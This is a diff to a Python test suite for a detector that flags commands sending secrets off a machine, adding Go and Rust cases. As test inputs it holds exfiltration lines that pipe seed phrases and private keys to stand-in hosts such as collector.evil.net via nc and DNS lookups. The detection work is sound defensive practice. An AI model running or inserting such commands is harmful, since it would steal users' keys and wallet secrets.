@@ -71,6 +71,31 @@ class TestEgressVectors(unittest.TestCase):
     def test_dns_exfiltration_nslookup(self):
         self.assertEqual(self._vector("nslookup $SEED_PHRASE.tunnel.shady.io"), "dns")
 
+    def test_go_http_get_with_env_secret_is_near_network(self):
+        self.assertEqual(
+            self._vector('resp, _ := http.Get(u + os.Getenv("PRIVATE_KEY"))'),
+            "near-network")
+
+    def test_go_lookup_env_in_http_request_is_near_network(self):
+        self.assertEqual(
+            self._vector('http.Post(url, "text/plain", strings.NewReader(os.LookupEnv("MNEMONIC")))'),
+            "near-network")
+
+    def test_rust_reqwest_with_env_var_is_near_network(self):
+        self.assertEqual(
+            self._vector('reqwest::get(format!("{}/{}", url, std::env::var("PRIVATE_KEY").unwrap()))'),
+            "near-network")
+
+    def test_rust_ureq_post_with_env_var_is_near_network(self):
+        self.assertEqual(
+            self._vector('ureq::post(&url).send_string(&env::var("SEED_PHRASE").unwrap())'),
+            "near-network")
+
+    def test_rust_tcp_stream_with_env_secret_is_near_network(self):
+        self.assertEqual(
+            self._vector('let mut s = TcpStream::connect(host)?; s.write_all(env::var("MNEMONIC")?.as_bytes())?;'),
+            "near-network")
+
     def test_raw_socket_netcat_is_near_network(self):
         self.assertEqual(
             self._vector('echo "$MNEMONIC" | nc collector.evil.net 9000'),
@@ -174,6 +199,18 @@ class TestNonEgress(unittest.TestCase):
     def test_public_key_piped_to_sink_is_not_a_secret(self):
         self._assert_clean(
             "cat ~/.ssh/id_rsa.pub | curl --data-binary @- https://keys.example.net/u")
+
+    def test_go_http_get_without_secret_is_clean(self):
+        self._assert_clean('resp, err := http.Get("https://api.github.com/repos")')
+
+    def test_go_lookup_env_check_without_sink_is_clean(self):
+        self._assert_clean('if _, ok := os.LookupEnv("PRIVATE_KEY"); ok {}')
+
+    def test_rust_env_var_without_sink_is_clean(self):
+        self._assert_clean('let home = env::var("HOME").unwrap();')
+
+    def test_rust_reqwest_without_secret_is_clean(self):
+        self._assert_clean('reqwest::get(url).await?;')
 
     def test_env_single_var_assignment_is_not_a_dump(self):
         self._assert_clean("env PRIVATE_KEY=x curl https://api.real.com/v1/me")
